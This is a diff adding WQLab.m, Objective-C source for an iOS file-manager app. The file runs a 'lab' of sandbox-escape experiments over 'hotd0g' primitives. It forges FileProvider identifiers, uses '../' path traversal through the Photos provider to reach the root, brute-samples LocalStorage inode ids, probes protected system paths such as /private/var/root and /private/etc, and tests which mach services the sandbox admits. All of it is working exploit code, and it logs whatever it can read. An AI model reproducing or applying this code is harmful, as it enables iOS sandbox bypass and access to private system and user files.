@@ -1,0 +1,391 @@
+//
+//  WQLab.m
+//  WQ Files
+//
+//  See WQLab.h. Read-only experiments over the hotd0g primitives: every
+//  grant is consumed and released again, nothing is written to a target.
+//
+
+#import "WQLab.h"
+#import "WQHotdog.h"
+#import "WQAccess.h"
+#import <dlfcn.h>
+#import <dirent.h>
+#import <sys/utsname.h>
+#import <unistd.h>
+
+// NSXPCConnection's initializer and accessors are marked unavailable on iOS;
+// the same local-declaration trick WQHotdog.m uses.
+@protocol WQLabXPCConnection <NSObject>
+- (instancetype)initWithMachServiceName:(NSString *)name options:(NSUInteger)options;
+- (void)setInterruptionHandler:(void (^)(void))handler;
+- (NSError *)interruptionError;
+- (void)resume;
+- (void)invalidate;
+@end
+
+static void wq_lab_emit(NSMutableArray<NSString *> *lines, NSString *format, ...)
+    NS_FORMAT_FUNCTION(2, 3);
+
+static void wq_lab_emit(NSMutableArray<NSString *> *lines, NSString *format, ...)
+{
+    va_list args;
+    va_start(args, format);
+    NSString *line = [[NSString alloc] initWithFormat:format arguments:args];
+    va_end(args);
+    [lines addObject:line];
+    wq_log(@"lab: %@", line);
+}
+
+// "..", "../..", … `depth` levels, the item form the Photos traversal uses.
+static NSString *wq_lab_dotdot(NSUInteger depth)
+{
+    NSMutableArray<NSString *> *parts = [NSMutableArray arrayWithCapacity:depth];
+    for (NSUInteger i = 0; i < depth; i++) [parts addObject:@".."];
+    return [parts componentsJoinedByString:@"/"];
+}
+
+// Report one resolve result: the resolved path, whether the grant opened it,
+// and (for a directory) how many children it lists. Releases the handle.
+static void wq_lab_report(NSMutableArray<NSString *> *lines, NSString *what,
+                          int64_t handle, NSString *resolved, NSString *expected)
+{
+    if (handle < 0) {
+        wq_lab_emit(lines, @"MISS %@ (code %lld)", what, handle);
+        return;
+    }
+    NSString *target = resolved.length ? resolved : expected;
+    BOOL opens = wq_hotdog_lab_openable(target);
+    NSUInteger children = 0;
+    NSMutableArray<NSString *> *sample = [NSMutableArray array];
+    if (opens) {
+        DIR *dir = opendir(target.fileSystemRepresentation);
+        if (dir) {
+            struct dirent *e;
+            while ((e = readdir(dir))) {
+                if (e->d_namlen == 1 && e->d_name[0] == '.') continue;
+                if (e->d_namlen == 2 && e->d_name[0] == '.' && e->d_name[1] == '.') continue;
+                children++;
+                if (sample.count < 3) {
+                    NSString *name = [NSFileManager.defaultManager
+                        stringWithFileSystemRepresentation:e->d_name length:e->d_namlen];
+                    if (name) [sample addObject:name];
+                }
+            }
+            closedir(dir);
+        }
+    }
+    NSString *samplePart = sample.count
+        ? [NSString stringWithFormat:@" (e.g. %@)", [sample componentsJoinedByString:@", "]]
+        : @"";
+    wq_lab_emit(lines, @"HIT %@ -> %@ (opens=%d, %lu children)%@", what, target ?: @"?",
+                opens, (unsigned long)children, samplePart);
+    wq_hotdog_lab_release(handle);
+}
+
+// One forged-FileProvider resolve, reported. expected is the path the caller
+// hoped for (it can differ: the daemon may answer with a parent).
+static void wq_lab_try(NSMutableArray<NSString *> *lines, NSString *what,
+                       NSString *provider, NSString *domain, NSString *item, NSString *expected)
+{
+    NSString *resolved = nil;
+    int64_t handle = wq_hotdog_lab_resolve_item(provider, domain, item, &resolved);
+    wq_lab_report(lines, what, handle, resolved, expected);
+}
+
+#pragma mark - experiments
+
+static void wq_lab_environment(NSMutableArray<NSString *> *lines)
+{
+    struct utsname u;
+    uname(&u);
+    NSOperatingSystemVersion v = NSProcessInfo.processInfo.operatingSystemVersion;
+    NSString *machine = [NSString stringWithUTF8String:u.machine];
+    wq_lab_emit(lines, @"INFO device %@ (%@), iOS %ld.%ld.%ld",
+                machine ?: @"?", [NSProcessInfo.processInfo localizedModel] ?: @"?",
+                (long)v.majorVersion, (long)v.minorVersion, (long)v.patchVersion);
+
+    NSString *blob = nil;
+    BOOL carrier = wq_hotdog_lab_carrier(&blob);
+    wq_lab_emit(lines, @"INFO carrier=%d blob=%@", carrier,
+                blob.length > 24 ? [blob substringToIndex:24] : blob);
+
+    NSString *error = nil;
+    BOOL connected = wq_hotdog_lab_connect(&error);
+    wq_lab_emit(lines, @"INFO siriactionsd connection=%@%@", connected ? @"ok" : @"failed",
+                error ? [NSString stringWithFormat:@" (%@)", error] : @"");
+}
+
+// The two routes WQ Files already uses, as a control: if these miss, the
+// forged-item experiments below cannot work either.
+static BOOL wq_lab_baseline(NSMutableArray<NSString *> *lines)
+{
+    wq_lab_emit(lines, @"== baseline ==");
+    NSString *resolved = nil;
+    int64_t photos = wq_hotdog_lab_resolve_item(@"com.apple.mobileslideshow.PhotosFileProvider",
+                                                @"", @"../../../../..", &resolved);
+    wq_lab_report(lines, @"Photos ../../../../.. (mobile root)", photos, resolved, @"/private/var/mobile");
+    resolved = nil;
+    int64_t fid = wq_hotdog_lab_resolve_item(@"com.apple.FileProvider.LocalStorage",
+                                             @"", @"fid=1", &resolved);
+    wq_lab_report(lines, @"LocalStorage fid=1", fid, resolved, nil);
+    return photos >= 0 || fid >= 0;
+}
+
+// How far "../" climbs out of the Photos tree. The provider's own root sits
+// four levels under Containers, so depth 4 = Containers, 5 = the mobile
+// home, 6 = /private/var, 7 = /private, 8 = /; anything above that is new.
+static void wq_lab_traversal(NSMutableArray<NSString *> *lines, CFAbsoluteTime deadline)
+{
+    wq_lab_emit(lines, @"== traversal depth (PhotosFileProvider) ==");
+    for (NSUInteger depth = 1; depth <= 10; depth++) {
+        if (CFAbsoluteTimeGetCurrent() > deadline) {
+            wq_lab_emit(lines, @"INFO traversal stopped at depth %lu (time budget)", (unsigned long)depth - 1);
+            break;
+        }
+        NSString *item = wq_lab_dotdot(depth);
+        wq_lab_try(lines, [NSString stringWithFormat:@"depth %lu (%@)", (unsigned long)depth, item],
+                   @"com.apple.mobileslideshow.PhotosFileProvider", @"", item, nil);
+    }
+}
+
+// The domain segment of the forged identifier. WQ Files always sends an empty
+// one; a name the provider knows might open another part of its tree.
+static void wq_lab_domains(NSMutableArray<NSString *> *lines, CFAbsoluteTime deadline)
+{
+    wq_lab_emit(lines, @"== domain sweep (PhotosFileProvider, item ..) ==");
+    NSArray<NSString *> *domains = @[@"Data", @"Documents", @"Library", @"AppBundles",
+                                     @"SystemGroup", @"Private", @"tmp", @"Caches", @"MobileDevice"];
+    for (NSString *domain in domains) {
+        if (CFAbsoluteTimeGetCurrent() > deadline) {
+            wq_lab_emit(lines, @"INFO domain sweep stopped (time budget)");
+            break;
+        }
+        wq_lab_try(lines, [NSString stringWithFormat:@"domain %@/..", domain],
+                   @"com.apple.mobileslideshow.PhotosFileProvider", domain, @"..", nil);
+    }
+}
+
+// Known and guessed FileProvider identifiers. A guess that resolves opens a
+// provider nobody has probed from an app before.
+static void wq_lab_providers(NSMutableArray<NSString *> *lines, CFAbsoluteTime deadline)
+{
+    wq_lab_emit(lines, @"== provider sweep (items . and ..) ==");
+    NSArray<NSString *> *providers = @[@"com.apple.FileProvider.CloudDocs", @"com.apple.CloudDocs",
+                                       @"com.apple.FileProvider.Synced", @"com.apple.fileprovider.fileproviderxpc",
+                                       @"com.apple.FilesUI", @"com.apple.FileProvider",
+                                       @"com.apple.mobileslideshow.PhotosFileProvider",
+                                       @"com.apple.FileProvider.LocalStorage"];
+    for (NSString *provider in providers) {
+        if (CFAbsoluteTimeGetCurrent() > deadline) {
+            wq_lab_emit(lines, @"INFO provider sweep stopped (time budget)");
+            break;
+        }
+        for (NSString *item in @[@".", @".."]) {
+            wq_lab_try(lines, [NSString stringWithFormat:@"%@ item %@", provider.lastPathComponent, item],
+                       provider, @"", item, nil);
+        }
+    }
+}
+
+// LocalStorage resolves fid=<inode> for any inode on the data volume. Sample
+// the low ids (the range the boot-root search probes) and a few sparse high
+// ones, and record what each resolves to: this maps what is reachable beyond
+// the paths WQ Files asks for by name.
+static void wq_lab_fid_sampling(NSMutableArray<NSString *> *lines, CFAbsoluteTime deadline)
+{
+    wq_lab_emit(lines, @"== fid sampling (LocalStorage) ==");
+    NSMutableSet<NSString *> *paths = [NSMutableSet set];
+    NSUInteger hits = 0, probes = 0;
+    for (unsigned long long i = 1; i <= 96; i++) {
+        if (CFAbsoluteTimeGetCurrent() > deadline) {
+            wq_lab_emit(lines, @"INFO fid sampling stopped at fid=%llu (time budget)", i);
+            break;
+        }
+        probes++;
+        NSString *resolved = nil;
+        int64_t handle = wq_hotdog_lab_resolve_item(@"com.apple.FileProvider.LocalStorage", @"",
+                                                    [NSString stringWithFormat:@"fid=%llu", i], &resolved);
+        if (handle >= 0) {
+            hits++;
+            [paths addObject:resolved ?: @"?"];
+            wq_lab_emit(lines, @"HIT fid=%llu -> %@", i, resolved);
+            wq_hotdog_lab_release(handle);
+        }
+    }
+    for (NSNumber *n in @[@256, @512, @1024, @4096, @16384, @65536, @262144]) {
+        if (CFAbsoluteTimeGetCurrent() > deadline) break;
+        unsigned long long i = n.unsignedLongLongValue;
+        probes++;
+        NSString *resolved = nil;
+        int64_t handle = wq_hotdog_lab_resolve_item(@"com.apple.FileProvider.LocalStorage", @"",
+                                                    [NSString stringWithFormat:@"fid=%llu", i], &resolved);
+        if (handle >= 0) {
+            hits++;
+            [paths addObject:resolved ?: @"?"];
+            wq_lab_emit(lines, @"HIT fid=%llu -> %@", i, resolved);
+            wq_hotdog_lab_release(handle);
+        }
+    }
+    wq_lab_emit(lines, @"INFO fid sampling: %lu of %lu probes resolved, %lu distinct paths",
+                (unsigned long)hits, (unsigned long)probes, (unsigned long)paths.count);
+    for (NSString *path in [paths.allObjects sortedArrayUsingSelector:@selector(compare:)])
+        wq_lab_emit(lines, @"INFO   fid path %@", path);
+}
+
+// The plain-bookmark route (no forged identifier): can the daemon resolve a
+// bookmark of a path outside the roots WQ Files uses? The in-tree controls
+// first, then the out-of-tree guesses.
+static void wq_lab_plain(NSMutableArray<NSString *> *lines, CFAbsoluteTime deadline)
+{
+    wq_lab_emit(lines, @"== plain bookmark probes ==");
+    NSArray<NSString *> *paths = @[@"/private/var/mobile/Containers",
+                                   @"/private/var/mobile/Library/Preferences",
+                                   @"/private/var/db/MobileInstallation",
+                                   @"/private/var/db/ConfigurationProfiles",
+                                   @"/private/var/db/MobileUserTrust",
+                                   @"/private/var/log",
+                                   @"/private/var/root",
+                                   @"/private/var/containers",
+                                   @"/private/var/MobileSoftwareUpdate",
+                                   @"/private/etc",
+                                   @"/private/preboot",
+                                   @"/System/Library/LaunchDaemons",
+                                   @"/usr/lib",
+                                   @"/usr/share"];
+    for (NSString *path in paths) {
+        if (CFAbsoluteTimeGetCurrent() > deadline) {
+            wq_lab_emit(lines, @"INFO plain probes stopped (time budget)");
+            break;
+        }
+        NSString *error = nil;
+        int64_t handle = wq_hotdog_lab_plain(path, &error);
+        if (handle < 0) {
+            wq_lab_emit(lines, @"MISS plain %@ (%@)", path, error ?: @"code");
+            continue;
+        }
+        NSUInteger children = 0;
+        DIR *dir = opendir(path.fileSystemRepresentation);
+        if (dir) {
+            struct dirent *e;
+            while ((e = readdir(dir))) {
+                if (e->d_namlen == 1 && e->d_name[0] == '.') continue;
+                if (e->d_namlen == 2 && e->d_name[0] == '.' && e->d_name[1] == '.') continue;
+                children++;
+            }
+            closedir(dir);
+        }
+        wq_lab_emit(lines, @"HIT plain %@ (%lu children)", path, (unsigned long)children);
+        wq_hotdog_lab_release(handle);
+    }
+}
+
+// Which mach services the sandbox lets this app look up, and which answer a
+// connection. sandbox_check's raw value is reported as-is (the man page says
+// 1 = allow, 0 = deny, -1 = error; WQHotdog.m reads > 0 as denied — the
+// connection result below is the ground truth).
+static void wq_lab_mach(NSMutableArray<NSString *> *lines, CFAbsoluteTime deadline)
+{
+    wq_lab_emit(lines, @"== mach-service probes ==");
+    typedef int (*sandbox_check_fn)(pid_t, const char *, int, ...);
+    sandbox_check_fn check = (sandbox_check_fn)dlsym(RTLD_DEFAULT, "sandbox_check");
+    NSArray<NSString *> *services = @[@"com.apple.siri.VoiceShortcuts.xpc",
+                                      @"com.apple.siriactionsd",
+                                      @"com.apple.siri.actions.xpc",
+                                      @"com.apple.FileProvider.xpc",
+                                      @"com.apple.fileprovider.fileproviderxpc",
+                                      @"com.apple.containermanagerd",
+                                      @"com.apple.ContainerManager",
+                                      @"com.apple.mobile.installation_proxy",
+                                      @"com.apple.springboard",
+                                      @"com.apple.diskarbitrationd",
+                                      @"com.apple.fairplayd"];
+    Class connClass = NSClassFromString(@"NSXPCConnection");
+    for (NSString *name in services) {
+        if (CFAbsoluteTimeGetCurrent() > deadline) {
+            wq_lab_emit(lines, @"INFO mach probes stopped (time budget)");
+            break;
+        }
+        int raw = check ? check(getpid(), "mach-lookup", 2, name.fileSystemRepresentation) : -1;
+        if (!connClass) {
+            wq_lab_emit(lines, @"INFO %@ sandbox_check raw=%d (NSXPCConnection unavailable)", name, raw);
+            continue;
+        }
+        dispatch_semaphore_t gate = dispatch_semaphore_create(0);
+        id<WQLabXPCConnection> conn = [(id<WQLabXPCConnection>)[connClass alloc]
+            initWithMachServiceName:name options:0];
+        if (!conn) {
+            wq_lab_emit(lines, @"MISS %@ (connection init failed, sandbox_check raw=%d)", name, raw);
+            continue;
+        }
+        // The handler only signals: reading interruptionError from it would
+        // capture the connection into its own handler (a retain cycle).
+        [conn setInterruptionHandler:^{
+            dispatch_semaphore_signal(gate);
+        }];
+        [conn resume];
+        long waited = dispatch_semaphore_wait(gate, dispatch_time(DISPATCH_TIME_NOW, (int64_t)(1.2 * NSEC_PER_SEC)));
+        if (waited == 0) {
+            NSError *interrupted = [conn interruptionError];
+            wq_lab_emit(lines, @"MISS %@ interrupted (%@ %ld), sandbox_check raw=%d", name,
+                        interrupted.domain ?: @"?", (long)interrupted.code, raw);
+        } else {
+            wq_lab_emit(lines, @"HIT %@ alive (no interruption in 1.2s), sandbox_check raw=%d", name, raw);
+        }
+        [conn invalidate];
+    }
+}
+
+#pragma mark - run
+
+NSString *wq_lab_run(NSString **outError)
+{
+    if (outError) *outError = nil;
+    NSMutableArray<NSString *> *lines = [NSMutableArray array];
+    CFAbsoluteTime start = CFAbsoluteTimeGetCurrent();
+    CFAbsoluteTime deadline = start + 170.0;
+
+    wq_lab_emit(lines, @"== WQ Files lab ==");
+    wq_lab_environment(lines);
+
+    BOOL baseline = wq_lab_baseline(lines);
+    if (!baseline) {
+        wq_lab_emit(lines, @"INFO baseline missed: the forged routes need a working carrier and service (Settings → Troubleshooting → hotd0g Local Setup); skipping the forged-item experiments");
+    } else {
+        wq_lab_traversal(lines, deadline);
+        wq_lab_domains(lines, deadline);
+        wq_lab_providers(lines, deadline);
+        wq_lab_fid_sampling(lines, deadline);
+    }
+    wq_lab_plain(lines, deadline);
+    wq_lab_mach(lines, deadline);
+
+    NSUInteger hits = 0, misses = 0;
+    for (NSString *line in lines) {
+        if ([line hasPrefix:@"HIT"]) hits++;
+        else if ([line hasPrefix:@"MISS"]) misses++;
+    }
+    double seconds = CFAbsoluteTimeGetCurrent() - start;
+
+    // Save the report next to the app's own data, so it survives and can be
+    // shared; fall back to the temporary directory when that fails.
+    NSFileManager *fm = NSFileManager.defaultManager;
+    NSString *dir = [fm URLsForDirectory:NSApplicationSupportDirectory inDomain:NSUserDomainMask].firstObject.path;
+    NSDateFormatter *stamp = [NSDateFormatter new];
+    stamp.dateFormat = @"yyyyMMdd-HHmmss";
+    NSString *name = [NSString stringWithFormat:@"wq-lab-%@.log", [stamp stringFromDate:NSDate.date]];
+    NSString *logPath = dir.length ? [dir stringByAppendingPathComponent:name]
+                                   : [NSTemporaryDirectory() stringByAppendingPathComponent:name];
+    wq_lab_emit(lines, @"INFO lab finished in %.0fs: %lu hits, %lu misses, log %@", seconds,
+                (unsigned long)hits, (unsigned long)misses, logPath);
+    NSError *writeError = nil;
+    if (![lines writeToFile:logPath atomically:YES encoding:NSUTF8StringEncoding error:&writeError]) {
+        logPath = [NSTemporaryDirectory() stringByAppendingPathComponent:name];
+        if (![lines writeToFile:logPath atomically:YES encoding:NSUTF8StringEncoding error:&writeError]) {
+            wq_log(@"lab: the report could not be saved: %@", writeError);
+        }
+    }
+
+    return [NSString stringWithFormat:@"Lab finished in %.0f seconds: %lu hits, %lu misses.\nReport saved to %@",
+            seconds, (unsigned long)hits, (unsigned long)misses, logPath];
+}
